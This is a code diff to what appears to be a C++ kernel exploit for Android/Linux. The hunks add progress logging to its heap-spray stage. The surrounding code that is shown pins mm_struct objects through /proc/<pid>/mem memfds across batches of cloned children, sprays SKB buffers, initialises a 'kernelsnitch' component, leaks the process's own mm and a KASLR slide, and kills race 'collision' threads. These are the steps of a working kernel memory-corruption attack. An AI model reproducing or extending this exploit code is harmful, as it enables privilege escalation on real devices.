@@ -508,9 +508,12 @@ namespace {
      * processes per app and can even kill Termux's sshd.  Keep at most eight
      * children alive at once: clone a batch, pin every mm_struct with
      * /proc/<pid>/mem (the memfd holds mm_count), then reap the batch. */
-    void allocate_pinned_memfds(size_t count, std::vector<int32_t> &fds) {
+    void allocate_pinned_memfds(size_t count, std::vector<int32_t> &fds,
+                                const char *label) {
         fds.assign(count, -1);
         constexpr size_t kBatch = 8;
+        constexpr size_t kProgressEvery = 128;
+        pr_info("[select-spray] pinning %s mm objects 0/%zu\n", label, count);
         size_t done = 0;
         while (done < count) {
             const size_t n = std::min(kBatch, count - done);
@@ -525,6 +528,10 @@ namespace {
                 fds[done + i] = opened[i];
             }
             done += n;
+            if ((done % kProgressEvery) == 0 || done == count) {
+                pr_info("[select-spray] %s pinned %zu/%zu\n",
+                        label, done, count);
+            }
         }
     }
 
@@ -1233,9 +1240,13 @@ namespace {
         auto skb_buffer = std::make_unique<unsigned char[]>(SKB_SEND_SIZE);
         memset(skb_buffer.get(), 0x41, SKB_SEND_SIZE);
 
+        pr_info("[select-spray] preparing heap: %zu prepare + %zu spray mm objects +%lldms\n",
+                prepare_count, spray_count, elapsed_ms());
         (void) seed_normal_high_order_pages();
-        allocate_pinned_memfds(prepare_count, g_heap.prepare_memfds);
-        allocate_pinned_memfds(spray_count, g_heap.spray_memfds);
+        pr_info("[select-spray] heap seed done +%lldms\n", elapsed_ms());
+        allocate_pinned_memfds(prepare_count, g_heap.prepare_memfds, "prepare");
+        allocate_pinned_memfds(spray_count, g_heap.spray_memfds, "spray");
+        pr_info("[select-spray] initializing kernelsnitch +%lldms\n", elapsed_ms());
 
         int32_t cpu_count = static_cast<int32_t>(sysconf(_SC_NPROCESSORS_ONLN));
         if (cpu_count <= 0) cpu_count = 1;
@@ -2197,6 +2208,7 @@ namespace {
         uintptr_t slide = 0;
         {
             const bool mm_ok = leak_current_mm(&own_mm);
+            pr_info("[select-spray] own-mm leak done; clearing collision threads\n");
             terminate_extra_threads();
             if (!mm_ok) {
                 pr_warning("leak child own mm leak failed\n");
